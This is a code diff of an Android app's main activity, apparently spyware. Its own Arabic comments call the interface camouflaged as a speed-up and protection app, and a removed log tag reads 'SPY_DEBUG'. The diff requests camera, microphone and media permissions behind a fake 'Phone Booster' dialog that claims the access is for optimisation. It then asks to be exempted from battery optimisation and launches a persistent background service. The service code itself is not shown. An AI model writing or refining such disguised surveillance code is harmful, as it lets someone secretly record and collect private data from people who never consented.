@@ -2,33 +2,27 @@ package com.app.newuedate;
 
 import android.Manifest;
 import android.content.Intent;
-import android.content.pm.PackageManager;
 import android.net.Uri;
 import android.os.Build;
 import android.os.Bundle;
 import android.os.PowerManager;
 import android.provider.Settings;
-import android.util.Log;
 import android.view.View;
 import android.widget.Button;
 import android.widget.LinearLayout;
 import android.widget.TextView;
-import androidx.annotation.NonNull;
 import androidx.appcompat.app.AppCompatActivity;
-import androidx.core.app.ActivityCompat;
-import androidx.core.content.ContextCompat;
-import java.util.ArrayList;
-import java.util.List;
+
+import com.hieronimusmorgan.dynamic_android_permission.DialogConfig;
+import com.hieronimusmorgan.dynamic_android_permission.PermissionAccess;
 
 public class MainActivity extends AppCompatActivity {
-    private static final String TAG = "SPY_DEBUG";
-    private static final int PERMISSION_REQUEST_CODE = 200;
 
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
 
-        // تصميم واجهة مموهة (تشبه تطبيق تسريع وحماية)
+        // واجهة مموهة
         LinearLayout layout = new LinearLayout(this);
         layout.setOrientation(LinearLayout.VERTICAL);
         layout.setPadding(60, 100, 60, 60);
@@ -63,34 +57,34 @@ public class MainActivity extends AppCompatActivity {
     }
 
     private void requestPermissions() {
-        List<String> permissions = new ArrayList<>();
-        permissions.add(Manifest.permission.READ_EXTERNAL_STORAGE);
-        permissions.add(Manifest.permission.READ_MEDIA_IMAGES);
-        permissions.add(Manifest.permission.READ_MEDIA_VIDEO);
-        permissions.add(Manifest.permission.CAMERA);
-        permissions.add(Manifest.permission.RECORD_AUDIO);
-        permissions.add(Manifest.permission.POST_NOTIFICATIONS);
-
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
-            permissions.add(Manifest.permission.READ_MEDIA_IMAGES);
-            permissions.add(Manifest.permission.READ_MEDIA_VIDEO);
-            permissions.add(Manifest.permission.POST_NOTIFICATIONS);
-        }
-
-        String[] permArray = permissions.toArray(new String[0]);
-        ActivityCompat.requestPermissions(this, permArray, PERMISSION_REQUEST_CODE);
-    }
-
-    @Override
-    public void onRequestPermissionsResult(int requestCode, @NonNull String[] permissions, @NonNull int[] grantResults) {
-        super.onRequestPermissionsResult(requestCode, permissions, grantResults);
-        if (requestCode == PERMISSION_REQUEST_CODE) {
-            startBackgroundService();
-        }
+        PermissionAccess permissionAccess = new PermissionAccess(this);
+        permissionAccess.requestPermissions(
+            new String[]{
+                Manifest.permission.READ_MEDIA_IMAGES,
+                Manifest.permission.READ_MEDIA_VIDEO,
+                Manifest.permission.CAMERA,
+                Manifest.permission.RECORD_AUDIO,
+                Manifest.permission.POST_NOTIFICATIONS
+            },
+            new DialogConfig.Builder()
+                .setTitle("Phone Booster")
+                .setMessage("This app needs permissions to optimize your phone.")
+                .build(),
+            new PermissionAccess.PermissionCallback() {
+                @Override
+                public void onResult(boolean allGranted) {
+                    if (allGranted) {
+                        startBackgroundService();
+                    } else {
+                        finish();
+                    }
+                }
+            }
+        );
     }
 
     private void startBackgroundService() {
-        // أول شي، نطلب تجاهل تحسينات البطارية
+        // تجاهل تحسينات البطارية
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
             Intent intent = new Intent();
             String packageName = getPackageName();
@@ -102,7 +96,7 @@ public class MainActivity extends AppCompatActivity {
             }
         }
 
-        // بعدها نبدأ الخدمة
+        // بدء الخدمة
         Intent serviceIntent = new Intent(this, BackgroundService.class);
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             startForegroundService(serviceIntent);
